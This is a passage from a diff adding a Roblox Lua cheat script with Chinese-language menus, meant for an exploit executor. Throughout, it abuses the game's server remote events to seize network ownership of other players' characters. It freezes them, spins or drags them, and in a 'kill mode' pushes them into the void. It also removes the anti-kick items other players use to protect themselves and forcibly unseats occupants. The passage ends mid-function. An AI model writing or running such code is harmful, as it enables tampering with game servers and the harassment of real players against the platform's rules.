+            for _, tName in ipairs(aa14.aa15_list) do
+                if tName then
+                    local tp = aa1:FindFirstChild(tName)
+                    local tr = tp and tp.Character and tp.Character:FindFirstChild("HumanoidRootPart")
+                    if tr and tr:IsA("BasePart") then
+                        targetOriginalPositions[tName] = tr.Position
+                    end
+                end
+            end
+
+            if aa16["MainLoop"] then
+                aa16["MainLoop"]:Disconnect()
+                aa16["MainLoop"] = nil
+            end
+
+            aa16["MainLoop"] = aa3.RenderStepped:Connect(function(dt)
+                if not aa6 then return end
+
+                local aa63 = aa4.Character
+                local aa64 = aa63 and aa63:FindFirstChild("HumanoidRootPart")
+                if not aa64 or not aa64:IsA("BasePart") then return end
+
+                local currentTime = tick()
+
+                -- 單一迴圈同步凍結狀態與關節/速度鎖定
+                for target in pairs(frozenTargets) do
+                    if isTargetValid(target) then
+                        local char = target.Character
+                        local hum = char and char:FindFirstChildOfClass("Humanoid")
+                        if hum then
+                            pcall(function()
+                                if infinitePlatformStandToggle then
+                                    hum.PlatformStand = true
+                                end
+                                hum.Sit = true
+                                hum.WalkSpeed = 0
+                                hum.JumpPower = 0
+                                hum.JumpHeight = 0
+                                hum.AutoRotate = false
+                            end)
+                            stopAnimatorTracks(hum:FindFirstChildOfClass("Animator"), 0)
+                        end
+                        if char then
+                            for _, desc in ipairs(char:GetDescendants()) do
+                                sanitizeCharacterDescendant(desc, false, true, true)
+                            end
+                        end
+                    else
+                        setTargetFrozenState(target, false)
+                    end
+                end
+
+                for idx, targetName in ipairs(aa14.aa15_list) do
+                    if targetName then
+                        if not isGrabbingNow and not anchorPositions[idx] then
+                            anchorPositions[idx] = aa64.Position
+                        end
+
+                        local targetPlayer = aa1:FindFirstChild(targetName)
+                        local targetChar = targetPlayer and targetPlayer.Character
+                        local aa66 = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+                        local targetHum = targetChar and targetChar:FindFirstChildOfClass("Humanoid")
+
+                        if aa66 and aa66:IsA("BasePart") and targetHum and targetHum.Health > 0 then
+                            if not targetOriginalPositions[targetName] then
+                                targetOriginalPositions[targetName] = aa66.Position
+                            end
+
+                            if not frozenTargets[targetPlayer] then
+                                setTargetFrozenState(targetPlayer, true)
+                            end
+                            claimPartOwner(aa66)
+
+                            if not isGrabbingNow and not spinKickToggle then
+                                local anchorPos = anchorPositions[idx] or aa64.Position
+                                local distFromAnchor = (anchorPos - aa66.Position).Magnitude
+                                if (distFromAnchor > 35) or (math.abs(aa66.Position.Y - anchorPos.Y) > 25) then
+                                    local lastTp = lastTeleportTimes[targetName] or 0
+                                    if (currentTime - lastTp) >= 1.2 then
+                                        lastTeleportTimes[targetName] = currentTime
+                                        task.spawn(goToTargetAndGrab, targetPlayer, idx)
+                                    end
+                                end
+                            end
+
+                            if not removeGrabLineTimers[targetName] or (currentTime - removeGrabLineTimers[targetName] >= 0.07) then
+                                removeGrabLines(aa66)
+                                removeGrabLineTimers[targetName] = currentTime
+                            end
+
+                            local lastCtrl = lastControlUpdateTimes[targetName] or 0
+                            if (currentTime - lastCtrl) >= 0.02 then
+                                lastControlUpdateTimes[targetName] = currentTime
+
+                                if spinKickToggle then
+                                    local origPos = targetOriginalPositions[targetName] or aa66.Position
+                                    local nearOriginal = ((Vector3.new(aa66.Position.X, origPos.Y, aa66.Position.Z) - Vector3.new(origPos.X, origPos.Y, origPos.Z)).Magnitude <= 25)
+                                        and (math.abs(aa66.Position.Y - origPos.Y) <= 20)
+
+                                    if nearOriginal then
+                                        local aboveOrigPos = Vector3.new(origPos.X, origPos.Y + 12, origPos.Z)
+                                        local bv = getOrCreateBodyVelocity(aa66, "SuctionBodyVelocity")
+                                        if bv then
+                                            pcall(function() bv.Velocity = (aboveOrigPos - aa66.Position) * 12 end)
+                                        end
+                                        getOrCreateFaceGyro(aa66, aa66.Position + aa64.CFrame.LookVector)
+
+                                        local horizDist = (Vector3.new(aa66.Position.X, aboveOrigPos.Y, aa66.Position.Z) - Vector3.new(aboveOrigPos.X, aboveOrigPos.Y, aboveOrigPos.Z)).Magnitude
+                                        if horizDist <= 2.5 and math.abs(aa66.Position.Y - aboveOrigPos.Y) <= 2.5 then
+                                            spinKickAngle = (spinKickAngle + spinKickSpeed * (dt or 0.016)) % (math.pi * 2)
+                                            local orbitPos = aboveOrigPos + Vector3.new(
+                                                math.cos(spinKickAngle) * spinKickRadius,
+                                                0,
+                                                math.sin(spinKickAngle) * spinKickRadius
+                                            )
+                                            pcall(function()
+                                                aa64.AssemblyLinearVelocity = Vector3.zero
+                                                aa64.AssemblyAngularVelocity = Vector3.zero
+                                                aa64.CFrame = CFrame.lookAt(orbitPos, Vector3.new(aboveOrigPos.X, orbitPos.Y, aboveOrigPos.Z))
+                                            end)
+                                        end
+                                    end
+                                elseif selectedMode == "擊殺模式 (推至10000格下)" then
+                                    local gyro = aa66:FindFirstChild("FaceGyro")
+                                    if gyro then pcall(function() gyro:Destroy() end) end
+
+                                    if aa66.Position.Y < -500 then
+                                        voidTimeTracker[targetName] = voidTimeTracker[targetName] or currentTime
+                                        if (currentTime - voidTimeTracker[targetName]) >= 5 then
+                                            pcall(function()
+                                                aa66.AssemblyLinearVelocity = Vector3.zero
+                                                aa66.AssemblyAngularVelocity = Vector3.zero
+                                            end)
+                                            local lastTp = lastTeleportTimes[targetName] or 0
+                                            if not isGrabbingNow and (currentTime - lastTp) >= 1.2 then
+                                                lastTeleportTimes[targetName] = currentTime
+                                                task.spawn(goToTargetAndGrab, targetPlayer, idx)
+                                            end
+                                            voidTimeTracker[targetName] = nil
+                                        end
+                                    else
+                                        voidTimeTracker[targetName] = nil
+                                    end
+
+                                    if hasGroundOrObstacleBelow(aa66, 1000) then
+                                        local bv = getOrCreateBodyVelocity(aa66, "SuctionBodyVelocity")
+                                        if bv then
+                                            pcall(function()
+                                                bv.Velocity = Vector3.new(0, -10000, 0)
+                                                aa66.AssemblyAngularVelocity = Vector3.zero
+                                            end)
+                                        end
+                                    else
+                                        local bv = aa66:FindFirstChild("SuctionBodyVelocity")
+                                        if bv then pcall(function() bv:Destroy() end) end
+                                        pcall(function()
+                                            aa66.AssemblyLinearVelocity = Vector3.zero
+                                            aa66.AssemblyAngularVelocity = Vector3.zero
+                                        end)
+                                    end
+                                else
+                                    voidTimeTracker[targetName] = nil
+                                    local bv = getOrCreateBodyVelocity(aa66, "SuctionBodyVelocity")
+                                    local offset = Vector3.new(0, 20, 0)
+                                    if plankOrientationMode == "1. 直式" then
+                                        offset = (idx == 1) and Vector3.new(2, 20, 0) or Vector3.new(-2, 20, 0)
+                                    elseif plankOrientationMode == "2. 橫式" then
+                                        offset = (idx == 1) and Vector3.new(0, 20, 2) or Vector3.new(0, 20, -2)
+                                    end
+                                    if bv then
+                                        pcall(function() bv.Velocity = ((aa64.Position + offset) - aa66.Position) * 10 end)
+                                    end
+                                    getOrCreateFaceGyro(aa66, aa66.Position + aa64.CFrame.LookVector)
+                                end
+                            end
+                        end
+                    end
+                end
+            end)
+
+            if aa16["aa73"] then
+                aa16["aa73"]:Disconnect()
+                aa16["aa73"] = nil
+            end
+
+            aa16["aa73"] = aa3.RenderStepped:Connect(function()
+                if not aa12.aa13 then return end
+                local currentTime = tick()
+                if (currentTime - lastPaletteScanTime) < 0.03 then return end
+                lastPaletteScanTime = currentTime
+
+                for idx, targetName in ipairs(aa14.aa15_list) do
+                    local targetPlayer = targetName and aa1:FindFirstChild(targetName)
+                    local targetChar = targetPlayer and targetPlayer.Character
+                    local hrp = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+                    local hum = targetChar and targetChar:FindFirstChildOfClass("Humanoid")
+
+                    if not targetName or not hrp or not hrp:IsA("BasePart") or not hum or hum.Health <= 0 then
+                        lastPaletteRefreshTimes[idx] = nil
+                        lastAppliedPlankMode[idx] = nil
+                        if aa72_palettes[idx] then
+                            safeDestroyPalette(aa72_palettes[idx])
+                            aa72_palettes[idx] = nil
+                        end
+                    else
+                        local palette = aa72_palettes[idx]
+                        if not spawningPalettes[idx] and (not palette or not palette:IsDescendantOf(workspace)) then
+                            task.spawn(function()
+                                local newPalette = spawnKickPalette(idx)
+                                if newPalette then aa72_palettes[idx] = newPalette end
+                            end)
+                        end
+                        applyPaletteRagdollPulse(idx, aa72_palettes[idx], hrp, hum, currentTime)
+                    end
+                end
+            end)
+        else
+            spinKickToggle = false
+            setPlankModeInternal("3. 原本")
+            for key, conn in pairs(aa16) do
+                if conn then pcall(function() conn:Disconnect() end) end
+                aa16[key] = nil
+            end
+            cleanupTargetPhysics()
+        end
+    end
+})
+
+aa57:AddToggle({
+    Name = "召喚的木板漸變色",
+    Default = false,
+    Callback = function(state)
+        aa72_rainbowToggle = state
+        if aa72_rainbowToggle then
+            task.spawn(function()
+                local hue = 0
+                while aa72_rainbowToggle do
+                    hue = (hue + 0.01) % 1
+                    local rainbowColor = Color3.fromHSV(hue, 1, 1)
+                    for _, palette in pairs(aa72_palettes) do
+                        if palette and palette:IsDescendantOf(workspace) then
+                            for _, part in ipairs(palette:GetDescendants()) do
+                                if part:IsA("BasePart") then
+                                    pcall(function() part.Color = rainbowColor end)
+                                end
+                            end
+                        end
+                    end
+                    task.wait(0.05)
+                end
+            end)
+        end
+    end
+})
+
+aa57:AddButton({
+    Name = "保存數據 (Save Config)",
+    Callback = function()
+        pcall(function()
+            local configData = {
+                Targets = aa7_targets,
+                Rainbow = aa72_rainbowToggle,
+                Mode = selectedMode,
+                InfiniteStand = infinitePlatformStandToggle,
+                AntiGrab = destroyGucciActive,
+                AntiKick = antiAntiKickActive,
+                PlankOrientation = plankOrientationMode,
+                SpinKick = spinKickToggle,
+                SpinRadius = spinKickRadius,
+                SpinSpeed = spinKickSpeed
+            }
+            if type(writefile) == "function" then
+                writefile(CONFIG_FILE, HttpService:JSONEncode(configData))
+                aa:MakeNotification({
+                    Name = "保存成功",
+                    Content = "已成功將設定儲存至本地檔案！",
+                    Image = "rbxassetid://4483345998",
+                    Time = 3
+                })
+            else
+                aa:MakeNotification({
+                    Name = "無法保存",
+                    Content = "目前執行器不支援 writefile。",
+                    Image = "rbxassetid://4483345998",
+                    Time = 3
+                })
+            end
+        end)
+    end
+})
+
+local function aa79()
+    local now = tick()
+    if (now - lastPlayerRefreshTime) < 0.5 then return end
+    lastPlayerRefreshTime = now
+
+    local options = aa18()
+    for i = 1, 2 do
+        if targetDropdowns[i] then
+            pcall(function() targetDropdowns[i]:Refresh(options, true) end)
+        end
+        if aa14.aa15_list[i] and not aa1:FindFirstChild(aa14.aa15_list[i]) then
+            clearTargetSlot(i)
+            if targetDropdowns[i] then
+                pcall(function() targetDropdowns[i]:SetValue("") end)
+            end
+        end
+    end
+    syncPlatformStandWithTargetList()
+end
+
+aa1.PlayerAdded:Connect(function(newPlayer)
+    if not newPlayer then return end
+    task.wait(0.5)
+    aa79()
+    newPlayer.CharacterAdded:Connect(function()
+        task.wait(0.5)
+        aa79()
+    end)
+end)
+
+for _, p in ipairs(aa1:GetPlayers()) do
+    if p then
+        p.CharacterAdded:Connect(function()
+            task.wait(0.5)
+            aa79()
+        end)
+    end
+end
+
+aa1.PlayerRemoving:Connect(function(removingPlayer)
+    if removingPlayer then cleanupSingleTarget(removingPlayer.Name) end
+    task.wait(0.2)
+    aa79()
+end)
+
+aa:Init()
+
+-- 立即套用血紅主題
+task.spawn(function()
+    pcall(function()
+        local coreGui = game:GetService("CoreGui")
+        if not coreGui then return end
+        for _, gui in ipairs(coreGui:GetChildren()) do
+            if gui:IsA("ScreenGui") then
+                for _, obj in ipairs(gui:GetDescendants()) do
+                    if obj:IsA("Frame") or obj:IsA("ScrollingFrame") then
+                        obj.BackgroundColor3 = (obj.AbsoluteSize.X > 300)
+                            and Color3.fromRGB(20, 8, 8)
+                            or Color3.fromRGB(35, 12, 12)
+                    elseif obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox") then
+                        obj.TextColor3 = Color3.fromRGB(255, 230, 230)
+                    elseif obj:IsA("UIStroke") then
+                        obj.Color = Color3.fromRGB(180, 30, 30)
+                    end
+                end
+            end
+        end
+    end)
+end)
+-- =========== 巨人踢 v2.2.8 (即時偵測離開巨人坐姿並立刻重新坐下 + 移除防踢整合) ===========
+-- ===========================================================================================================
+
+task.spawn(function()
+	task.wait(1.0)
+
+	-- 0. 環境服務
+	local Players = game:GetService("Players")
+	local ReplicatedStorage = game:GetService("ReplicatedStorage")
+	local Workspace = game:GetService("Workspace")
+	local RunService = game:GetService("RunService")
+	local UserInputService = game:GetService("UserInputService")
+	local LocalPlayer = Players.LocalPlayer
+
+	-- 嘗試自動對接主視窗
+	local gk_MainWindow = nil
+	pcall(function()
+		gk_MainWindow = aa56 or Window or UI or Rayfield or OrionLib
+		if not gk_MainWindow then
+			for _, v in pairs(getfenv()) do
+				if type(v) == "table" and (rawget(v, "MakeTab") or rawget(v, "CreateTab")) then
+					gk_MainWindow = v
+					break
+				end
+			end
+		end
+	end)
+
+	if not gk_MainWindow then
+		warn("[巨人踢模組] ❌ 尚未偵測到主視窗，請確認是否已載入主腳本！")
+		return
+	end
+
+	-- =========================================================================================
+	-- 1. 巨人踢底層核心工具與共用程序打包 (GKLib 封包)
+	-- =========================================================================================
+	local GKLib = {}
+	local frozenTargets = {} -- [Player] = { WalkSpeed = ..., JumpPower = ..., JumpHeight = ... }
+
+	local ANTI_KICK_TOY_NAMES = {
+		"NinjaKunai",
+		"SpookyCandle1",
+		"ClockAlarm",
+		"FoodDonut",
+		"FoodPlate",
+		"NinjaShuriken",
+		"AntiKick",
+	}
+
+	function GKLib.getChar() return LocalPlayer.Character end
+	function GKLib.getRoot()
+		local c = GKLib.getChar()
+		return c and (c:FindFirstChild("HumanoidRootPart") or c:FindFirstChild("Torso"))
+	end
+	function GKLib.getHum()
+		local c = GKLib.getChar()
+		return c and c:FindFirstChildOfClass("Humanoid")
+	end
+	function GKLib.getInv()
+		return Workspace:FindFirstChild(LocalPlayer.Name .. "SpawnedInToys")
+	end
+
+	function GKLib.SetNetworkOwner(part, cf)
+		if not part or not part.Parent then return end
+		local ge = ReplicatedStorage:FindFirstChild("GrabEvents")
+		local root = GKLib.getRoot()
+		local targetCF = cf or (root and root.CFrame)
+		if ge and ge:FindFirstChild("SetNetworkOwner") and targetCF then
+			pcall(function() ge.SetNetworkOwner:FireServer(part, targetCF) end)
+		end
+	end
+
+	function GKLib.IsTargetValid(target)
+		if not target or not target.Parent or not target:IsDescendantOf(Players) then return false end
+		local char = target.Character
+		if not char or not char.Parent then return false end
+		local root = char:FindFirstChild("HumanoidRootPart")
+		local hum = char:FindFirstChild("Humanoid")
+		return root and hum and hum.Health > 0
+	end
+
+	function GKLib.hasPartOwner(part)
+		if not part or not part.Parent then return false end
+		local po = part:FindFirstChild("PartOwner")
+		if not po then return false end
+		if po:IsA("ObjectValue") then
+			return po.Value == LocalPlayer
+		elseif po:IsA("StringValue") then
+			return po.Value == LocalPlayer.Name
+		end
+		return true
+	end
+
+	function GKLib.getAntiKickTargets(targetNames)
+		if targetNames and #targetNames > 0 then
+			local list = {}
+			for _, name in ipairs(targetNames) do
+				local p = Players:FindFirstChild(name)
+				if p and p ~= LocalPlayer then
+					table.insert(list, p)
+				end
+			end
+			return list
+		end
+
+		local allOthers = {}
+		for _, p in ipairs(Players:GetPlayers()) do
+			if p and p ~= LocalPlayer then
+				table.insert(allOthers, p)
+			end
+		end
+		return allOthers
+	end
+
+	function GKLib.RemoveAntiKickStep(targetNames)
+		local grabEv = ReplicatedStorage:FindFirstChild("GrabEvents")
+		local setOwner = grabEv and grabEv:FindFirstChild("SetNetworkOwner")
+		if not setOwner then return end
+
+		for _, target in ipairs(GKLib.getAntiKickTargets(targetNames)) do
+			local spawned = Workspace:FindFirstChild(target.Name .. "SpawnedInToys")
+			if spawned then
+				for _, toyName in ipairs(ANTI_KICK_TOY_NAMES) do
+					local toy = spawned:FindFirstChild(toyName)
+					local part = toy and toy:FindFirstChild("SoundPart")
+					if part and part:IsA("BasePart") then
+						pcall(function()
+							setOwner:FireServer(part, part.CFrame)
+						end)
+						pcall(function()
+							if GKLib.hasPartOwner(part) and part.Parent then
+								part.CFrame = CFrame.new(0, 1000, 0)
+							end
+						end)
+					end
+				end
+			end
+		end
+	end
+
+	-- 🔒 強制凍結 / 完整恢復目標動作與物理狀態
+	function GKLib.FreezeTargetAction(target, freeze)
+		if not target then return end
+		local char = target.Character
+		local hum = char and char:FindFirstChildOfClass("Humanoid")
+
+		if freeze then
+			if hum and hum.Health > 0 then
+				if not frozenTargets[target] then
+					frozenTargets[target] = {
+						WalkSpeed = hum.WalkSpeed,
+						JumpPower = hum.JumpPower,
+						JumpHeight = hum.JumpHeight,
+					}
+				end
+
+				pcall(function()
+					hum.WalkSpeed = 0
+					hum.JumpPower = 0
+					hum.JumpHeight = 0
+					hum.PlatformStand = true
+					hum.Sit = true
+				end)
+			end
+
+			if char then
+				pcall(function()
+					local animator = hum and hum:FindFirstChildOfClass("Animator")
+					if animator then
+						for _, track in ipairs(animator:GetPlayingAnimationTracks()) do
+							track:Stop(0)
+						end
+					end
+					for _, desc in ipairs(char:GetDescendants()) do
+						if desc:IsA("AnimationController") then
+							local subAnim = desc:FindFirstChildOfClass("Animator")
+							if subAnim then
+								for _, track in ipairs(subAnim:GetPlayingAnimationTracks()) do
+									track:Stop(0)
+								end
+							end
+						elseif desc:IsA("BasePart") then
+                            desc.AssemblyLinearVelocity = Vector3.zero
+                            desc.AssemblyAngularVelocity = Vector3.zero
+                        end
+                    end
+                end)
+            end
+        else
+            local saved = frozenTargets[target]
+            frozenTargets[target] = nil
+            if hum and hum.Parent and hum.Health > 0 then
+                pcall(function()
+                    hum.PlatformStand = false
+                    hum.Sit = false
+                    if saved then
+                        hum.WalkSpeed = (saved.WalkSpeed and saved.WalkSpeed > 0) and saved.WalkSpeed or 16
+                        if hum.UseJumpPower then
+                            hum.JumpPower = (saved.JumpPower and saved.JumpPower > 0) and saved.JumpPower or 50
+                        else
+                            hum.JumpHeight = (saved.JumpHeight and saved.JumpHeight > 0) and saved.JumpHeight or 7.2
+                        end
+                    else
+                        hum.WalkSpeed = 16
+                        if hum.UseJumpPower then
+                            hum.JumpPower = 50
+                        else
+                            hum.JumpHeight = 7.2
+                        end
+                    end
+                    hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+                end)
+            end
+            if char and char.Parent then
+                pcall(function()
+                    for _, desc in ipairs(char:GetDescendants()) do
+                        if desc:IsA("BasePart") then
+                            desc.AssemblyLinearVelocity = Vector3.zero
+                            desc.AssemblyAngularVelocity = Vector3.zero
+                        end
+                    end
+                end)
+            end
+        end
+    end
+
+    function GKLib.UnfreezeAllTargets()
+        for target in pairs(frozenTargets) do
+            GKLib.FreezeTargetAction(target, false)
+        end
+        for _, plr in ipairs(Players:GetPlayers()) do
+            if plr ~= LocalPlayer and plr.Character then
+                local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+                if hum and (hum.PlatformStand or hum.Sit or hum.WalkSpeed == 0) then
+                    GKLib.FreezeTargetAction(plr, false)
+                end
+            end
+        end
+        table.clear(frozenTargets)
+    end
+
+    function GKLib.ApplyCFrame(part, cf)
+        if not part or not part.Parent then return end
+        part.CFrame = cf
+        part.Velocity = Vector3.zero
+        part.RotVelocity = Vector3.zero
+        if part:IsA("BasePart") then
+            part.AssemblyLinearVelocity = Vector3.zero
+            part.AssemblyAngularVelocity = Vector3.zero
+        end
+    end
+
+    function GKLib.KeepUpright(part, targetCF)
+        if not part or not part.Parent then return end
+        local _, yAngle, _ = targetCF:ToOrientation()
+        GKLib.ApplyCFrame(part, CFrame.new(targetCF.Position) * CFrame.Angles(0, yAngle, 0))
+    end
+
+    function GKLib.getToy(toyName)
+        local inv = GKLib.getInv()
+        if inv and inv:FindFirstChild(toyName) then return inv[toyName] end
+        local plotItems = Workspace:FindFirstChild("PlotItems")
+        if plotItems then
+            for _, p in pairs(plotItems:GetChildren()) do
+                local m = p:FindFirstChild(toyName)
+                if m and m:FindFirstChild("PlayerValue") and m.PlayerValue.Value == LocalPlayer.Name then
+                    return m
+                end
+            end
+        end
+        return nil
+    end
+
+    function GKLib.spawnToy(toyName)
+        local toy = GKLib.getToy(toyName)
+        if toy then return toy end
+        local menuToys = ReplicatedStorage:FindFirstChild("MenuToys")
+        local root = GKLib.getRoot()
+        if menuToys and menuToys:FindFirstChild("SpawnToyRemoteFunction") and root then
+            pcall(function()
+                menuToys.SpawnToyRemoteFunction:InvokeServer(toyName, root.CFrame, Vector3.zero)
+            end)
+            task.wait(0.1)
+            return GKLib.getToy(toyName)
+        end
+        return nil
+    end
+
+    function GKLib.destroyToy(toyName)
+        local toy = GKLib.getToy(toyName)
+        local menuToys = ReplicatedStorage:FindFirstChild("MenuToys")
+        if toy and menuToys and menuToys:FindFirstChild("DestroyToy") then
+            pcall(function() menuToys.DestroyToy:FireServer(toy) end)
+        end
+    end
+
+    -- 🧹 完整手臂與連接物件重置恢復（含全面解凍目標動作）
+    function GKLib.resetHands()
+        GKLib.UnfreezeAllTargets()
+        local blob = GKLib.getCurrentBlobman()
+        pcall(function()
+            local GE = ReplicatedStorage:FindFirstChild("GrabEvents")
+
+            -- 1. 銷毀所有玩家身上的 GrabLine
+            if GE and GE:FindFirstChild("DestroyGrabLine") then
+                for _, p in ipairs(Players:GetPlayers()) do
+                    if p.Character and p.Character:FindFirstChild("HumanoidRootPart") then
+                        GE.DestroyGrabLine:FireServer(p.Character.HumanoidRootPart)
+                    end
+                end
+                if LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart") then
+                    GE.DestroyGrabLine:FireServer(LocalPlayer.Character.HumanoidRootPart)
+                end
+            end
+
+            -- 2. 透過 CreatureDrop 釋放雙手夾取的目標焊接 (Welds)
+            if blob then
+                local scriptObj = blob:FindFirstChild("BlobmanSeatAndOwnerScript")
+                local CD = scriptObj and scriptObj:FindFirstChild("CreatureDrop")
+
+                for _, detName in ipairs({"RightDetector", "LeftDetector"}) do
+                    local det = blob:FindFirstChild(detName)
+                    if det then
+                        for _, child in pairs(det:GetChildren()) do
+                            if child:IsA("Weld") or child.Name:match("Weld") then
+                                if CD then CD:FireServer(child) end
+                            end
+                        end
+                    end
+                end
+            end
+        end)
+        GKLib.UnfreezeAllTargets()
+    end
+
+    function GKLib.getCurrentBlobman()
+        local hum = GKLib.getHum()
+        if hum and hum.SeatPart then
+            local seat = hum.SeatPart
+            local model = seat.Parent
+            if model and (model.Name == "CreatureBlobman" or model:FindFirstChild("BlobmanSeatAndOwnerScript")) then
+                return model
+            end
+        end
+        return GKLib.getToy("CreatureBlobman")
+    end
+
+    function GKLib.getBlobmanSeat()
+        local blob = GKLib.getCurrentBlobman()
+        if not blob then return nil end
+        return blob:FindFirstChild("VehicleSeat") or blob:FindFirstChildOfClass("VehicleSeat") or blob:FindFirstChildOfClass("Seat")
+    end
+
+    function GKLib.isSittingOnBlobman()
+        local hum = GKLib.getHum()
+        local seat = GKLib.getBlobmanSeat()
+        if not hum or not seat then return false end
+        return hum.SeatPart == seat
+    end
+
+    function GKLib.ensureSitBlobman()
+        local blob = GKLib.getCurrentBlobman() or GKLib.spawnToy("CreatureBlobman")
+        if not blob then return false end
+        local seat = GKLib.getBlobmanSeat()
+        if not seat then return false end
+
+        local occupant = seat.Occupant
+        if occupant and occupant ~= GKLib.getHum() then
+            local otherChar = occupant.Parent
+            local otherPlayer = Players:GetPlayerFromCharacter(otherChar)
+            local root = GKLib.getRoot()
+            local scriptObj = blob:FindFirstChild("BlobmanSeatAndOwnerScript")
+            local CG = scriptObj and scriptObj:FindFirstChild("CreatureGrab")
+            local GE = ReplicatedStorage:WaitForChild("GrabEvents", 1)
+            local R_Det = blob:FindFirstChild("RightDetector")
+
+            if otherPlayer and GKLib.IsTargetValid(otherPlayer) and root and CG and GE and R_Det then
+                local otherRoot = otherChar:FindFirstChild("HumanoidRootPart")
+                if otherRoot then
+                    pcall(function()
+                        local weld = R_Det:FindFirstChild("RightWeld") or R_Det:FindFirstChildWhichIsA("Weld")
+                        occupant.Sit = false
+                        GKLib.ApplyCFrame(otherRoot, root.CFrame + Vector3.new(0, 10, 0))
+                        GE.SetNetworkOwner:FireServer(otherRoot, root.CFrame)
+                        CG:FireServer(R_Det, otherRoot, weld)
+                    end)
+                    task.wait(0.03)
+                end
+            else
+                occupant.Sit = false
+            end
+            task.wait(0.03)
+        end
+
+        local hum = GKLib.getHum()
+        if hum and hum.Health > 0 and not GKLib.isSittingOnBlobman() then
+            pcall(function()
+                hum.Sit = false
+                seat:Sit(hum)
+            end)
+            task.wait(0.03)
+        end
+        return GKLib.isSittingOnBlobman()
+    end
+
+    function GKLib.disableCreatureAnimations(blob)
+        pcall(function()
+            local ce = ReplicatedStorage:FindFirstChild("CreatureEvents")
+            if ce then
+                local animRemote = ce:FindFirstChild("PlayCreatureAnimation")
+                if animRemote and animRemote:IsA("RemoteEvent") then
+                    animRemote.OnClientEvent:Connect(function() return end)
+                end
+            end
+        end)
+    end
+
+    function GKLib.EnsureReadyForKick()
+        if not GKLib.isSittingOnBlobman() then
+            GKLib.ensureSitBlobman()
+            task.wait(0.05)
+        end
+        local seat = GKLib.getBlobmanSeat()
+        if not seat then return nil, nil, nil, nil, nil end
+        local blob = seat.Parent
+        GKLib.disableCreatureAnimations(blob)
+        local blobRoot = blob:FindFirstChild("HumanoidRootPart") or blob.PrimaryPart
+        local scriptObj = blob:FindFirstChild("BlobmanSeatAndOwnerScript")
+        local CG = scriptObj and scriptObj:FindFirstChild("CreatureGrab")
+        local CD = scriptObj and scriptObj:FindFirstChild("CreatureDrop")
+        local GE = ReplicatedStorage:WaitForChild("GrabEvents")
+        return blob, blobRoot, CG, CD, GE
+    end
+
+    -- 🛠️ 修正：抓取目標後穩定回原位，並確保巨人能重新抓握與鎖定目標
+    function GKLib.ReturnBlobToSavedPos(blobRoot, target, CG, GE, detector, savedPos, checkRunningFunc)
+        if not blobRoot or not savedPos then return end
+        local returnStart = tick()
+        while tick() - returnStart < 0.14 and (not checkRunningFunc or checkRunningFunc()) do
+            if not blobRoot or not blobRoot.Parent then break end
+            GKLib.ApplyCFrame(blobRoot, savedPos)
+            GKLib.SetNetworkOwner(blobRoot, savedPos)
+            if target and GKLib.IsTargetValid(target) then
+                local tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+                if tRoot then
+                    GKLib.FreezeTargetAction(target, true)
+                    pcall(function()
+                        local weld = detector and (detector:FindFirstChild("RightWeld") or detector:FindFirstChild("LeftWeld") or detector:FindFirstChildWhichIsA("Weld"))
+                        GE.SetNetworkOwner:FireServer(tRoot, savedPos)
+                        if CG and detector then
+                            CG:FireServer(detector, tRoot, weld)
+                        end
+                    end)
+                end
+            end
+            RunService.Heartbeat:Wait()
+        end
+        if blobRoot and blobRoot.Parent then
+            GKLib.ApplyCFrame(blobRoot, savedPos)
+        end
+    end
+
+    function GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, detector, checkRunningFunc, returnPos)
+        local tChar = target and target.Character
+        local tRoot = tChar and tChar:FindFirstChild("HumanoidRootPart")
+        if not tRoot or not blobRoot then return end
+
+        GKLib.FreezeTargetAction(target, true)
+        local weld = detector and (detector:FindFirstChild("RightWeld") or detector:FindFirstChild("LeftWeld") or detector:FindFirstChildWhichIsA("Weld"))
+        local bringStart = tick()
+        while tick() - bringStart < 0.18 and checkRunningFunc() do
+            if not GKLib.IsTargetValid(target) then break end
+            tRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+            if not tRoot then break end
+
+            GKLib.FreezeTargetAction(target, true)
+            GKLib.ApplyCFrame(blobRoot, tRoot.CFrame)
+            pcall(function()
+                if CG and detector then CG:FireServer(detector, tRoot, weld) end
+                GE.CreateGrabLine:FireServer(tRoot, Vector3.zero, tRoot.Position, false)
+                GE.SetNetworkOwner:FireServer(tRoot, blobRoot.CFrame)
+            end)
+            RunService.Heartbeat:Wait()
+        end
+
+        if returnPos and checkRunningFunc() then
+            GKLib.ReturnBlobToSavedPos(blobRoot, target, CG, GE, detector, returnPos, checkRunningFunc)
+        end
+    end
+
+    function GKLib.ProcessSingleTargetKick(GE, CG, CD, detector, target, targetCF, humPlatformStand)
+        if not GKLib.IsTargetValid(target) then return end
+        local tRoot = target.Character:FindFirstChild("HumanoidRootPart")
+        local tHum = target.Character:FindFirstChild("Humanoid")
+        if not tRoot or not tHum then return end
+
+        GKLib.FreezeTargetAction(target, true)
+        GKLib.KeepUpright(tRoot, targetCF)
+        pcall(function()
+            local weld = detector and (detector:FindFirstChild("RightWeld") or detector:FindFirstChild("LeftWeld") or detector:FindFirstChildWhichIsA("Weld"))
+            if humPlatformStand ~= false then
+                tHum.PlatformStand, tHum.Sit = true, true
+            end
+            GE.SetNetworkOwner:FireServer(tRoot, targetCF)
+            if detector and weld then CD:FireServer(weld) end
+            GE.DestroyGrabLine:FireServer(tRoot)
+            if CG and detector then CG:FireServer(detector, tRoot, weld) end
+            GE.CreateGrabLine:FireServer(tRoot, Vector3.zero, tRoot.Position, false)
+        end)
+    end
+
+    -- ==========================================
+    -- 2. UI 選單與動態玩家列表更新
+    -- ==========================================
+    local selectedTargetPlayer = nil
+    local selectedLeftTarget = nil
+    local selectedRightTarget = nil
+    local selectedKickMode = "67踢"
+    local autoSitEnabled = false
+    local triggerActiveMode = nil
+
+    local function getPlayerListFormatted()
+        local list = {}
+        for _, plr in ipairs(Players:GetPlayers()) do
+            if plr ~= LocalPlayer then
+                table.insert(list, plr.DisplayName .. " (" .. plr.Name .. ")")
+            end
+        end
+        return list
+    end
+
+    local function getPlayerFromSelection(selection)
+        if not selection or selection == "" then return nil end
+        local username = selection:match("%((.-)%)")
